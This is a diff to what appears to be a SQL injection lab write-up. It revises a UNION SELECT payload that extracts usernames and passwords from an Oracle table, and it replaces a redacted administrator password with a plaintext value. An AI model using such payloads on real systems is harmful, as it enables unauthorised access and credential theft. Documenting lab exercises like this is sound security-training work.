@@ -185,8 +185,8 @@ After discovering the `USERS_TQKNJL` table, I queried the Oracle `ALL_TAB_COLUMN
 The response revealed the following column names:
 
 ```text
-username_tozszs
-password_gggrmk
+USERNAME_BKWQBN
+PASSWORD_AJOFHN
 ```
 
 These columns contained username and password information.
@@ -202,14 +202,14 @@ After identifying the table and its columns, I constructed a UNION query to retr
 **Payload:**
 
 ```sql
-' UNION SELECT username_tozszs,password_gggrmk FROM USERS_TQKNJL --
+' UNION SELECT USERNAME_BKWQBN, PASSWORD_AJOFHN FROM USERS_TQKNJL --
 ```
 
 The response revealed administrator credentials.
 
 ```text
 Username: administrator
-Password: [REDACTED]
+Password: iiidrfneszhgkzn5pdgu
 ```
 
 **Evidence:**
